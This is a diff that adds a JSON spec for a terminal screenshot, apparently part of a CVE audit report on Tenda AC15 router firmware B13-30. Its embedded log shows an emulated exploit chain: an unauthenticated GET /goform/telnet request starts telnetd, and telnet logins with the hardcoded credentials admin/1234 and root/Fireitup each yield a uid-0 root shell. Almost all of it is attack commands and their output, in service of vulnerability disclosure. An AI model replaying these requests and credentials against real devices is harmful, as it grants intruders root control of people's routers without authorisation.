@@ -1,0 +1,16 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Tenda/AC15__B13-30/image/3_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  10,
+  28,
+  33,
+  34,
+  52,
+  57,
+  58
+ ],
+ "title": "Emulation (full-system QEMU, armel): unauthenticated GET /goform/telnet starts telnetd; telnet login admin/1234 and root/Fireitup gives a uid-0 shell",
+ "code": "# full-system QEMU (qemu-system-arm -M virt, Linux 6.1.0-50-armmp), vendor rootfs of B13-30, /bin/httpd\n# host 127.0.0.1:46741 -> guest 192.168.0.1:80 ; no Cookie header is sent\n\n$ GET /main.html          # control: ordinary admin page\nHTTP/1.0 302 Redirect\nServer: Http Server\nLocation: http://192.168.0.1/index.html\n\n$ GET /goform/telnet      # no cookie, no body\nload telnetd success.\n\n# guest console: ps | grep telnetd ; netstat -ltn | grep ':23 '\n  199 root       0:00 telnetd\ntcp        0      0 :::23                   :::*                    LISTEN\n\n$ telnet 192.168.0.1 23   # driven from the guest console\n\nEntering character mode\nEscape character is '^]'.\n\n(none) login: \n[driver sends: admin]\nadmin\n\nPassword: \n[driver sends: 1234]\n\nDec 28 09:11:45 login[205]: root login on 'pts/0'\n~ # \n[driver sends: grep -i uid /proc/self/status]\n\n~ # grep -i uid /proc/self/status\nUid:\n    0       0       0       0\n~ # \n~ # exit\nConnection closed by foreign host\n#\n\n$ telnet 192.168.0.1 23   # driven from the guest console\n\nEntering character mode\nEscape character is '^]'.\n\n(none) login: \n[driver sends: root]\nroot\n\nPassword: \n[driver sends: Fireitup]\n\nDec 28 09:11:53 login[220]: root login on 'pts/0'\n~ # \n[driver sends: grep -i uid /proc/self/status]\n\n~ # grep -i uid /proc/self/status\nUid:\n    0       0       0       0\n~ # \n~ # exit\nConnection closed by foreign host\n#\n"
+}
